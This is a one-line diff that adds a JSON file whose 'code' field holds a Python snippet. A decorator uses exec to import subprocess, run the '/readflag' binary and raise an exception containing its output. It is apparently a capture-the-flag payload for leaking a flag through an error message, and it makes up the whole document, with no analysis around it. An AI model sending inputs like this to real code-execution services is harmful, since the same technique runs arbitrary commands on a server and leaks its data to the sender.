@@ -1,0 +1,1 @@
+{"code": "@exec('raise Exception(__import__(\"subprocess\").check_output([\"/readflag\"]))')\ndef foo():\n    pass"}
